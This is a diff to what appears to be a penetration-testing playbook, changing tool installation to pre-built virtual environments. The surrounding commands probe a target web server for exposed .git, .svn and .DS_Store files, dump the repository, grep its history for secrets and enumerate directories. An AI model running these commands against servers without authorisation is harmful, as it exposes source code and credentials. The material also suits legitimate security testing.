@@ -147,9 +147,10 @@ curl -s "https://$TARGET/.git/HEAD" | grep -q "ref:" && echo "[+] .git exposed!"
 curl -s "https://$TARGET/.svn/entries"   # url="file:///var/svn/repos/<repo>", last-author, uuid
 curl -s "https://$TARGET/_svn/entries"   # alternate SVN dir name
 
-# If exposed, reconstruct repo
-pip3 install git-dumper
+# If exposed, reconstruct repo (venv auto-installed by scripts/setup/install.sh)
+source "$TOOLS_DIR/git-dumper/venv/bin/activate"
 git-dumper "https://$TARGET/.git/" /tmp/dumped-repo/
+deactivate
 
 # Grep for secrets in all git history
 cd /tmp/dumped-repo && \
@@ -243,13 +244,15 @@ done
 # .DS_Store files on macOS-deployed web servers reveal directory structure
 curl -s "https://$TARGET/.DS_Store" | xxd | head -10
 
-pip3 install ds_store
-python3 -c "
+# .DS_Store parse (venv auto-installed by scripts/setup/install.sh)
+source "$TOOLS_DIR/ds-store/venv/bin/activate"
+python -c "
 from ds_store import DSStore
 with DSStore.open('/tmp/ds_store_test', 'r') as d:
     for entry in d:
         print(entry.filename)
 "
+deactivate
 
 # Recursive .DS_Store enumeration
 python3 ds_store_exp.py "https://$TARGET/"
